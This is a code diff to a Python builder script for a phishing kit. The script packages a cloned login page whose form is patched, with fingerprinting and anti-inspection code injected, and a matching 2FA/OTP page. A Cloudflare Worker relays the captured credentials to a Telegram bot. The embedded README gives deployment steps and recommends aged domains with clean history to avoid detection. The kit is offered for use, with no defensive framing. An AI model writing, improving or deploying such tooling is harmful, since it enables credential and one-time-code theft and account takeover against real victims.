@@ -121,13 +121,32 @@ def write_verify_page(outdir: Path, worker_url: str | None) -> None:
 
 
 def write_supporting(outdir: Path, name: str, redirect_url: str) -> None:
+    """Worker files at root; Pages static files under outdir/page/."""
+    # --- Worker (root) ---
     shutil.copy2(ROOT / "worker.js", outdir / "worker.js")
     toml = (TEMPLATES / "wrangler.toml").read_text(encoding="utf-8")
     toml = toml.replace("__NAME__", name).replace("__REDIRECT_URL__", redirect_url)
     (outdir / "wrangler.toml").write_text(toml, encoding="utf-8")
+
+    # --- Pages subtree ---
+    page_dir = outdir / "page"
+    page_dir.mkdir(parents=True, exist_ok=True)
+
+    # move already-generated HTML into page/
+    for name_html in ("index.html", "verify.html"):
+        src_f = outdir / name_html
+        if src_f.exists():
+            shutil.move(str(src_f), str(page_dir / name_html))
+
     for f in ("robots.txt", "sitemap.xml", "_redirects"):
-        shutil.copy2(TEMPLATES / f, outdir / f)
-    print("[+] worker.js wrangler.toml robots.txt sitemap.xml _redirects")
+        shutil.copy2(TEMPLATES / f, page_dir / f)
+
+    pages_toml = (TEMPLATES / "wrangler.pages.toml").read_text(encoding="utf-8")
+    pages_toml = pages_toml.replace("__NAME__", name)
+    (page_dir / "wrangler.toml").write_text(pages_toml, encoding="utf-8")
+
+    print("[+] worker.js + wrangler.toml (root)")
+    print("[+] page/  (index.html verify.html _redirects robots.txt sitemap.xml wrangler.toml)")
 
 
 def write_readme(outdir: Path, url: str, name: str, redirect_url: str, worker_url: str | None) -> None:
@@ -140,16 +159,16 @@ Worker name: {name}
 
 FILES
 -----
-index.html      Cleaned one-file clone (SingleFile artefacts stripped, form patched,
-                autocomplete + fingerprint + anti-inspect + session timeout injected)
-verify.html     Matching 2FA / OTP page (session linked via cookie / hidden field)
-page.zip        Ready-to-upload archive: index.html + verify.html + _redirects + robots + sitemap
-worker.js       Multi-step Cloudflare Worker (form + JSON, rate-limit, Telegram,
-                returns 2FA HTML after login step, 302 after final step)
-wrangler.toml   Config with REDIRECT_URL + rate-limit vars
-_redirects      Cloudflare Pages route helpers (/login /verify → correct pages)
-robots.txt      Basic robots
-sitemap.xml     Minimal sitemap
+page/           Cloudflare Pages frontend (open this folder for pages deploy)
+  index.html    Cleaned one-file clone + form patch + fingerprint/anti-inspect inject
+  verify.html   Matching 2FA / OTP page (session linked)
+  _redirects    /login /verify route helpers
+  robots.txt    Basic robots
+  sitemap.xml   Minimal sitemap
+  wrangler.toml Pages-only config (pages_build_output_dir = ".")
+page.zip        Same frontend files, ready for Direct Upload
+worker.js       Multi-step Cloudflare Worker (root)
+wrangler.toml   Worker-only config (root) — secrets + REDIRECT_URL
 README.txt      This file
 
 QUICK START
@@ -159,7 +178,7 @@ QUICK START
    - Start chat with the bot → /start
    - https://api.telegram.org/bot<TOKEN>/getUpdates → note chat.id
 
-2. Deploy worker
+2. Deploy Worker (backend — root of the package)
    cd {outdir}
    npx wrangler secret put TELEGRAM_BOT_TOKEN
    npx wrangler secret put TELEGRAM_CHAT_ID
@@ -168,14 +187,15 @@ QUICK START
    # note the workers.dev (or custom) URL
 
 3. Point forms at the worker
-   - If you passed --worker-url at build time it is already set.
-   - Otherwise open index.html + verify.html and set every form action=
-     to the full worker URL (or keep /capture if you serve from the same origin).
+   - If you passed --worker-url at build time it is already set inside page/*.html.
+   - Otherwise edit page/index.html + page/verify.html and set every form action=
+     to the full worker URL.
 
-4. Frontend hosting (recommended: Cloudflare Pages)
-   - Upload page.zip via Pages → Create → Upload assets → deploy
-   - Or: npx wrangler pages deploy . --project-name=your-project
-   - page.zip already contains index.html + verify.html + _redirects + robots + sitemap
+4. Deploy Pages frontend
+   cd {outdir}/page
+   npx wrangler pages deploy . --project-name=your-pages-project
+   # OR upload ../page.zip via Dashboard → Pages → Direct Upload
+   # Public link = the Pages URL (never the Worker URL)
 
 5. Custom domain / aged domain (strongly recommended)
    - Prefer domains with real WHOIS age and clean history.
@@ -220,16 +240,17 @@ Flags used
 
 
 def write_pages_zip(outdir: Path) -> None:
-    """Zip the static frontend files for Cloudflare Pages Direct Upload."""
+    """Zip the contents of page/ for Cloudflare Pages Direct Upload."""
+    page_dir = outdir / "page"
     names = ["index.html", "verify.html", "_redirects", "robots.txt", "sitemap.xml"]
     zip_path = outdir / "page.zip"
     with zipfile.ZipFile(zip_path, "w", compression=zipfile.ZIP_DEFLATED) as zf:
         for name in names:
-            f = outdir / name
+            f = page_dir / name
             if f.exists():
                 zf.write(f, arcname=name)
             else:
-                print(f"[!] missing {name}, skipped in page.zip")
+                print(f"[!] missing page/{name}, skipped in page.zip")
     print(f"[+] {zip_path}  ({zip_path.stat().st_size} bytes)")
 
 
@@ -268,11 +289,15 @@ def main() -> None:
     write_pages_zip(outdir)
 
     print("\n[✓] package ready")
+    print(f"    # Worker (root):")
     print(f"    cd {outdir}")
     print("    npx wrangler secret put TELEGRAM_BOT_TOKEN")
     print("    npx wrangler secret put TELEGRAM_CHAT_ID")
     print("    npx wrangler deploy")
-    print("    # frontend: upload page.zip via Cloudflare Pages → Direct Upload")
+    print(f"    # Pages frontend:")
+    print(f"    cd {outdir}/page")
+    print("    npx wrangler pages deploy . --project-name=<pages-project>")
+    print("    # or upload ../page.zip via Cloudflare Pages → Direct Upload")
 
 
 if __name__ == "__main__":
